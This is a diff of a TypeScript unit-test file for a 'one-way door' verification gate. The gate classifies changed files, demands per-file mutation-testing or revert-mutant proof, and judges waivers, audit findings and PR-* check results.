@@ -217,69 +317,90 @@ describe('P0-3 fix: the audit, the PR-* fence and the repair', () => {
 // =============================================================================================
 // Pure unit tests: one-way-proof.ts
 
-const ch = (path: string, deleted = false): OneWayChange => ({ path, deleted })
 const M = (killed: number, tested: number, timedOut = 0) => ({ killed, tested, timedOut })
+const js = (path = 'src/a.js', sites = 3, mutants = M(3, 3)): OneWayFile => ({ path, cls: 'js', sites, mutants })
+const nonjs = (path: string): OneWayFile => ({ path, cls: 'non-js', sites: 0, mutants: M(0, 0) })
 const noAudit: OneWayAudit = { warnings: [], waivers: [] }
 const proofsOf = (runs: OneWayProofs['runs'] = [], shared: string[] = []) => async (): Promise<OneWayProofs> => ({ runs, shared })
-const pass = (cmd = 'node --test') => ({ id: 'PR-1', cmd, exitCode: 0, timedOut: false, modified: [] })
+const pass = (cmd = 'node --test') => ({ id: 'PR-1', cmd, exitCode: 0, timedOut: false, modified: [], removed: [] })
+const caught = async () => ({ detected: true, by: 'verify_cmd' })
+const missed = async () => ({ detected: false, by: '' })
 const judge = (over: Partial<Parameters<typeof judgeOneWayDoor>[0]>) =>
-  judgeOneWayDoor({ changed: [ch('src/a.js')], waivers: [], models: [], mutants: M(3, 3), verifyCmd: 'node --test', audit: noAudit, proofs: proofsOf([pass()]), lint: () => [], ...over })
+  judgeOneWayDoor({ files: [js()], waivers: [], models: [], verifyCmd: 'node --test', refactor: false, audit: noAudit, proofs: proofsOf([pass()]), lint: () => [], revert: caught, ...over })
 const MM: OneWayWaiver = { gate: 'micro_mutation', reason: 'insufficient_mutable_operators' }
+const audit = (over: Partial<OneWayAudit>): OneWayAudit => ({ ...noAudit, ...over })
 
-describe('P0-3 fix: one-way-proof.ts', () => {
-  it('F5/F13: classifies .js .mjs .cjs .ts .mts .cts .jsx .tsx .vue .py .lua as logic; json/sql/yml/Dockerfile/sh/toml as config; md/txt/css/png as neutral', () => {
-    for (const path of ['a.js', 'a.mjs', 'a.cjs', 'a.ts', 'a.mts', 'a.cts', 'a.jsx', 'a.tsx', 'a.vue', 'a.svelte', 'a.py', 'a.lua', 'Makefile', 'a.html']) expect([path, classifyOneWayPath(path)]).toEqual([path, 'logic'])
-    for (const path of ['package.json', 'm/1.sql', 'ci.yml', 'a.yaml', 'Dockerfile', 'Dockerfile.prod', 'scripts/x.sh', 'Cargo.toml', 'types/a.d.ts', '.gitignore']) expect([path, classifyOneWayPath(path)]).toEqual([path, 'config'])
-    for (const path of ['README.md', 'notes.txt', 'a.css', 'logo.png', 'LICENSE']) expect([path, classifyOneWayPath(path)]).toEqual([path, 'neutral'])
-    expect(['a.ts', 'a.tsx', 'a.cjs', 'a.py', 'a.vue', 'a.d.ts'].map(isLogicModulePath)).toEqual([true, true, true, true, false, false])
+describe('P0-3 r3: one-way-proof.ts', () => {
+  it('F16/F22: JS = .js .mjs .cjs .ts .mts .cts .jsx .tsx; neutral = docs, tests dirs, verify/**, .swarm/**; everything else non-JS', () => {
+    for (const path of ['a.js', 'a.mjs', 'a.cjs', 'a.ts', 'a.mts', 'a.cts', 'a.jsx', 'a.tsx']) expect([path, classifyOneWayPath(path)]).toEqual([path, 'js'])
+    for (const path of ['a.vue', 'a.py', 'Makefile', 'a.html', 'a.tf', 'a.prisma', 'a.proto', 'a.xml', 'a.graphql', 'Dockerfile', 'a.sh', 'a.sql', 'ci.yml', 'package.json', 'a.css', 'types/a.d.ts']) expect([path, classifyOneWayPath(path)]).toEqual([path, 'non-js'])
+    for (const path of ['README.md', 'docs/x.mdx', 'notes.txt', 'verify/ledger.tsv', '.swarm/x.json', 'LICENSE']) expect([path, classifyOneWayPath(path)]).toEqual([path, 'neutral'])
   })
 
-  it('F2/F13: mutantsHold needs >= 1 tested and every one killed or timed out', () => {
-    expect([mutantsHold(M(0, 0)), mutantsHold(M(1, 1)), mutantsHold(M(2, 3, 1)), mutantsHold(M(2, 3)), mutantsHold(M(1, 3, 1))]).toEqual([false, true, true, false, false])
+  it('F17: deletions and comment-only JS changes are neutral; a string change is not', () => {
+    expect(classifyOneWayFile({ path: 'src/a.js', deleted: true, before: 'x', after: '' })).toBe('neutral')
+    expect(classifyOneWayFile({ path: 'src/a.js', deleted: false, before: 'const a = 1\n', after: '// why\nconst a = 1 /* c */\n\n' })).toBe('neutral')
+    expect(classifyOneWayFile({ path: 'src/a.js', deleted: false, before: "const u = 'https://staging'\n", after: "const u = 'https://prod'\n" })).toBe('js')
+    expect(classifyOneWayFile({ path: 'src/a.py', deleted: false, before: 'a = 1\n', after: '# c\na = 1\n' })).toBe('non-js')
+    expect(jsCodeOf("const u = 'a//b' // c\n/* x */ `t/*${1}*/`")).toBe("constu='a//b'`t/*${1}*/`")
   })
 
-  it('F6: isTrivialCommand', () => {
-    expect(['', 'true', ':', 'exit 0', 'echo ok', 'true && echo hi'].every(isTrivialCommand)).toBe(true)
-    expect(['grep -q x a', 'node --test', 'true && npm test'].some(isTrivialCommand)).toBe(false)
+  it('F21: mutantsHold needs >= 1 tested, every one detected, and >= 1 real kill', () => {
+    expect([mutantsHold(M(0, 0)), mutantsHold(M(1, 1)), mutantsHold(M(2, 3, 1)), mutantsHold(M(2, 3)), mutantsHold(M(0, 3, 3))]).toEqual([false, true, true, false, false])
   })
 
-  it('F1: the micro_mutation waiver is uncounted on the logic path once 1/1 mutant is killed', async () => {
-    expect(refusedOneWayWaivers([ch('src/ok.js')], [MM], [], M(1, 1))).toEqual([])
-    expect(await judge({ waivers: [MM], mutants: M(1, 1) })).toEqual({ ok: true })
+  it('F21: a JS file whose own mutants all timed out (0 real kills) is unproven', async () => {
+    const verdict = await judge({ files: [js('src/a.js', 3, M(0, 3, 3))] })
+    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false })
+    expect(verdict.ok === false && verdict.detail).toContain('0 killed + 3 timed out of 3')
   })
 
-  it('F2: a timed-out mutant counts as detected; the ratio says so', async () => {
-    expect(await judge({ mutants: M(2, 3, 1) })).toEqual({ ok: true })
+  it('F2: a timed-out mutant counts as detected next to a real kill; the ratio says so', async () => {
+    expect((await judge({ files: [js('src/a.js', 3, M(2, 3, 1))] })).ok).toBe(true)
     expect(oneWayMutantGuidance(M(1, 3, 1), ['src/c.js'])).toBe('one-way door: 1 killed + 1 timed out of 3 sampled changed-line mutant(s); needs every sampled mutant killed or timed out, or a passing block/seam verify model row pinning src/c.js')
   })
 
-  it('F4/F13: 0 tested on a kept JS file is never ok and never reads "needs 0/0"', async () => {
-    const verdict = await judge({ mutants: M(0, 0) })
-    expect(verdict.ok).toBe(false)
-    if (!verdict.ok) expect(verdict.detail).not.toContain('0/0')
-    const waived = await judge({ mutants: M(0, 0), waivers: [MM] })
-    expect(waived.ok).toBe(false)
-    if (!waived.ok) expect(waived.detail).not.toContain('0/0')
+  it('F15: each JS file needs its own proof: a fully killed sibling never vouches for a file with 0 own tested mutants', async () => {
+    const verdict = await judge({ files: [js('src/a.js'), js('src/b.js', 2, M(0, 0))] })
+    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN' })
+    expect(verdict.ok === false && verdict.detail).toMatch(/^one-way door: src\/b\.js \(\.js, 2 mutable changed-line site\(s\), 0 own mutants tested\)/)
   })
 
-  it('F13 (D5): 1 killed of 3 tested without timeouts is unproven', async () => {
-    expect((await judge({ mutants: M(1, 3) })).ok).toBe(false)
+  it('F15/F17: a JS file with no mutable changed line rests on its own revert mutant', async () => {
+    const reverted: string[][] = []
+    const revert = async (paths: readonly string[]) => {
+      reverted.push([...paths])
+      return { detected: paths[0] !== 'src/b.js', by: 'verify_cmd' }
+    }
+    expect((await judge({ files: [js('src/a.js'), js('src/c.js', 0, M(0, 0))], revert })).ok).toBe(true)
+    expect(reverted).toEqual([['src/c.js']])
+    const verdict = await judge({ files: [js('src/a.js'), js('src/b.js', 0, M(0, 0))], revert })
+    expect(verdict.ok === false && verdict.detail).toMatch(/restoring src\/b\.js \(\.js, no mutable changed line\) to base/)
+    expect(await judge({ files: [js('src/b.js', 0, M(0, 0))], revert: missed, refactor: true })).toEqual({ ok: true, notes: ['behaviour-preserving refactor (unproven): src/b.js'] })
   })
 
-  it('F13 (D6): a failing or timed-out sole PR-* fails the JS path, naming it', async () => {
-    const failed = await judge({ proofs: proofsOf([{ ...pass(), exitCode: 1 }]) })
-    expect(failed).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN' })
-    const hung = await judge({ proofs: proofsOf([{ ...pass(), exitCode: 124, timedOut: true }]) })
-    expect(hung.ok === false && hung.detail).toContain('PR-1 `node --test` timed out')
+  it('F16: the non-JS files share one revert mutant; never a JS model demand', async () => {
+    const reverted: string[][] = []
+    const revert = async (paths: readonly string[]) => {
+      reverted.push([...paths])
+      return { detected: false, by: '' }
+    }
+    const verdict = await judge({ files: [nonjs('infra/a.tf'), nonjs('Makefile')], revert })
+    expect(reverted).toEqual([['infra/a.tf', 'Makefile']])
+    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false })
+    expect(verdict.ok === false && verdict.detail).toBe("non-JS one-way door: restoring infra/a.tf, Makefile to base leaves verify_cmd and the task's PR-* passing; add a check (test or PR-*) that fails when infra/a.tf, Makefile are restored to base")
+    expect(await judge({ files: [nonjs('infra/a.tf')], revert: caught })).toEqual({ ok: true, notes: [] })
+    expect(await judge({ files: [], revert: missed })).toEqual({ ok: true, notes: ['neutral-only: no file needs a proof'] })
   })
 
-  it('F13 (D7/D11): a bounded model row proves only with an all-killed tally; an exhaustive one always', () => {
+  it('F13 (D7/D11): a bounded model row proves only with an all-killed tally; an exhaustive one always', async () => {
     const row = (tier: string, mutants?: { killed: number; tested: number }): OneWayModel => ({ id: 'm', tier, mutants, files: ['src/a.js'] })
-    expect(modelProves(row('exhaustive'), M(0, 0))).toBe(true)
-    expect(modelProves(row('bounded'), M(0, 0))).toBe(false)
-    expect(modelProves(row('bounded', { killed: 1, tested: 2 }), M(0, 0))).toBe(false)
-    expect(modelProves(row('bounded', { killed: 2, tested: 2 }), M(0, 0))).toBe(true)
-    expect(modelProves(row('unverified'), M(0, 0))).toBe(false)
+    expect(modelProves(row('exhaustive'))).toBe(true)
+    expect(modelProves(row('bounded'))).toBe(false)
+    expect(modelProves(row('bounded', { killed: 1, tested: 2 }))).toBe(false)
+    expect(modelProves(row('bounded', { killed: 2, tested: 2 }))).toBe(true)
+    expect(modelProves(row('unverified'))).toBe(false)
+    expect((await judge({ files: [js('src/a.js', 2, M(0, 0))], models: [row('exhaustive')] })).ok).toBe(true)
   })
 
   it('D11: only a passing block / seam ledger row pinning a changed file is a one-way model', () => {
@@ -289,21 +410,35 @@ describe('P0-3 fix: one-way-proof.ts', () => {
     expect(oneWayModelRows([r('block', 'pass', ['src/a.js', 'src/q.js'])], ['src/a.js'])[0]).toEqual({ id: 'block-pass', tier: 'exhaustive', mutants: { killed: 3, tested: 3 }, files: ['src/a.js'] })
   })
 
-  it('F12: a model pinning one of two changed JS files leaves the other on the mutant path', async () => {
-    const model: OneWayModel = { id: 'm', tier: 'exhaustive', mutants: undefined, files: ['src/a.js'] }
-    const both = [ch('src/a.js'), ch('src/b.js')]
-    expect(await judge({ changed: [ch('src/a.js')], models: [model], waivers: [MM], mutants: M(0, 0) })).toEqual({ ok: true })
-    const verdict = await judge({ changed: both, models: [model], waivers: [MM], mutants: M(0, 0) })
-    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_WAIVER_REFUSED' })
-    expect(verdict.ok === false && verdict.detail).toContain('.js logic src/b.js')
+  it('F8/P3/P4: the per-file proof replaces micro_mutation, wiring, vacuous_test and layout_or_copy waivers; others count as a plan fault', async () => {
+    const replaced: OneWayWaiver[] = [MM, { gate: 'micro_mutation', reason: 'wiring_task' }, { gate: 'wiring', reason: 'wiring_task' }, { gate: 'vacuous_test', reason: 'wiring_task' }, { gate: 'layout_or_copy', reason: 'layout_or_copy_target', excused_files: ['src/a.css'] }, { gate: 'layout_or_copy', reason: 'layout_or_copy_target' }]
+    expect(countedOneWayWaivers(replaced)).toEqual([])
+    const red = { gate: 'red_on_base', reason: 'constraint_waiver' }
+    expect(countedOneWayWaivers([...replaced, red])).toEqual([red])
+    const verdict = await judge({ waivers: [MM, red] })
+    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_WAIVER_REFUSED', planFault: true })
+    expect(verdict.ok === false && verdict.detail).toContain('red_on_base (constraint_waiver)')
   })
 
-  it('F8/F13 (D8): config tasks drop only micro_mutation and doc layout_or_copy waivers', () => {
-    const changed = [ch('m/2.sql'), ch('README.md')]
-    expect(refusedOneWayWaivers(changed, [MM, { gate: 'layout_or_copy', reason: 'layout_or_copy_target', excused_files: ['README.md'] }], [], M(0, 0))).toEqual([])
-    const vac = { gate: 'vacuous_test', reason: 'constraint_waiver' }
-    expect(refusedOneWayWaivers(changed, [MM, vac], [], M(0, 0))).toEqual([vac])
-    expect(refusedOneWayWaivers([ch('package.json')], [{ gate: 'wiring', reason: 'wiring_task' }], [], M(0, 0))).toHaveLength(1)
+  it('P5/F20: a cswarm-waive line refuses a mixed JS + workflow door, is repairable, and says when it predates the task', async () => {
+    const files = [js(), nonjs('.github/workflows/r.yml')]
+    const added = await judge({ files, audit: audit({ waivers: [{ rule: 'DEVOPS-05', file: '.github/workflows/r.yml', line: 12, preexisting: false }] }) })
+    expect(added).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_WAIVER_REFUSED', planFault: false })
+    expect(added.ok === false && added.detail).not.toContain('predates')
+    const old = await judge({ files, audit: audit({ waivers: [{ rule: 'DEVOPS-05', file: '.github/workflows/r.yml', line: 12, preexisting: true }] }) })
+    expect(old.ok === false && old.detail).toContain('cswarm-waive DEVOPS-05 .github/workflows/r.yml:12, predates the task')
+    expect(old.ok === false && old.detail).toContain('remove the `cswarm-waive:` comment')
+  })
+
+  it('P6: strict audit warnings refuse a mixed JS + workflow door', async () => {
+    const verdict = await judge({ files: [js(), nonjs('.github/workflows/r.yml')], audit: audit({ warnings: [{ rule: 'DEVOPS-07', file: '.github/workflows/r.yml', line: 9 }] }) })
+    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false })
+  })
+
+  it('F13 (D6)/P12: a failing or timed-out sole PR-* is unproven and repairable, naming it', async () => {
+    expect(await judge({ proofs: proofsOf([{ ...pass(), exitCode: 1 }]) })).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false })
+    const hung = await judge({ proofs: proofsOf([{ ...pass(), exitCode: 0, timedOut: true }]) })
+    expect(hung.ok === false && hung.detail).toContain('PR-1 `node --test` timed out')
   })
 
   it('F3: shared PR-* are named as left to the wave gate', async () => {
@@ -311,34 +446,26 @@ describe('P0-3 fix: one-way-proof.ts', () => {
     expect(verdict.ok === false && verdict.detail).toContain('shared PR-2 left to the post-merge wave gate')
   })
 
-  it('F6: the config floor: trivial verify and trivial or no sole PR-* is refused as a plan fix; one solid PR-* suffices', async () => {
-    const cfg = { changed: [ch('package.json')], mutants: M(0, 0), waivers: [MM], verifyCmd: 'true' }
-    const none = await judge({ ...cfg, proofs: proofsOf([]) })
-    expect(none.ok === false && none.detail).toContain(ONE_WAY_PLAN_FIX)
-    expect((await judge({ ...cfg, proofs: proofsOf([pass('true')]) })).ok).toBe(false)
-    expect(await judge({ ...cfg, proofs: proofsOf([pass('grep -q 1.1.0 package.json')]) })).toEqual({ ok: true })
-    expect(await judge({ ...cfg, verifyCmd: 'grep -q 1.1.0 package.json', proofs: proofsOf([]) })).toEqual({ ok: true })
-  })
-
-  it('F7: audit warnings and cswarm-waive lines refuse a config door', async () => {
-    const cfg = { changed: [ch('.github/workflows/r.yml')], mutants: M(0, 0) }
-    expect(await judge({ ...cfg, audit: { warnings: [{ rule: 'DEVOPS-07', file: '.github/workflows/r.yml', line: 9 }], waivers: [] } })).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN' })
-    expect(await judge({ ...cfg, audit: { warnings: [], waivers: [{ rule: 'DEVOPS-05', file: '.github/workflows/r.yml', line: 12 }] } })).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_WAIVER_REFUSED' })
-  })
-
-  it('F9: a PR-* that modified a file is refused as a plan fix', async () => {
+  it('F9/F19: a PR-* that modified a tracked file is a plan fault (a field, not a marker); untracked output is only noted', async () => {
     const verdict = await judge({ proofs: proofsOf([{ ...pass(), modified: ['package.json'] }]) })
-    expect(verdict.ok === false && verdict.detail).toMatch(/PR-1 modified package\.json \(bytes restored\).*a plan change/)
+    expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: true })
+    expect(verdict.ok === false && verdict.detail).toMatch(/^one-way door: PR-1 modified package\.json \(bytes restored\)/)
+    expect(await judge({ proofs: proofsOf([{ ...pass(), removed: ['dist/a.js', 'dist/b.js'] }]) })).toEqual({ ok: true, notes: ['PR-1 output removed: dist/a.js, dist/b.js'] })
   })
 
-  it('F10: ONE_WAY_DOOR_UNPROVEN is a gate-repair code', () => {
+  it('F10/F20: the one-way stop codes are gate-repair codes (plan faults are filtered by their field)', () => {
     expect(GATE_REPAIR_CODES.has('ONE_WAY_DOOR_UNPROVEN')).toBe(true)
-    expect(GATE_REPAIR_CODES.has('ONE_WAY_DOOR_WAIVER_REFUSED')).toBe(false)
+    expect(GATE_REPAIR_CODES.has('ONE_WAY_DOOR_WAIVER_REFUSED')).toBe(true)
   })
 
-  it('F11: the ratio leads a refusal and survives a 400-char cap with a deep path', async () => {
+  it('F16: the Makefile label keeps its name', async () => {
+    const verdict = await judge({ files: [nonjs('Makefile')], lint: () => [{ code: 'LINT_X', file: 'Makefile', line: 2 }] })
+    expect(verdict.ok === false && verdict.detail).toBe('non-JS one-way door: agent-lint found 1 finding(s): LINT_X Makefile:2; fix them')
+  })
+
+  it('F11: the ratio leads a mutant refusal and survives a 400-char cap with a deep path', async () => {
     const deep = `src/${'very-deep-directory/'.repeat(12)}pay.js`
-    const verdict = await judge({ changed: [ch(deep)], mutants: M(1, 2), waivers: [{ gate: 'vacuous_test', reason: 'constraint_waiver' }, MM] })
+    const verdict = await judge({ files: [js(deep, 2, M(1, 2))] })
     expect(verdict.ok === false && verdict.detail.slice(0, 120)).toContain('one-way door: 1 killed + 0 timed out of 2 sampled changed-line mutant(s)')
   })
 })
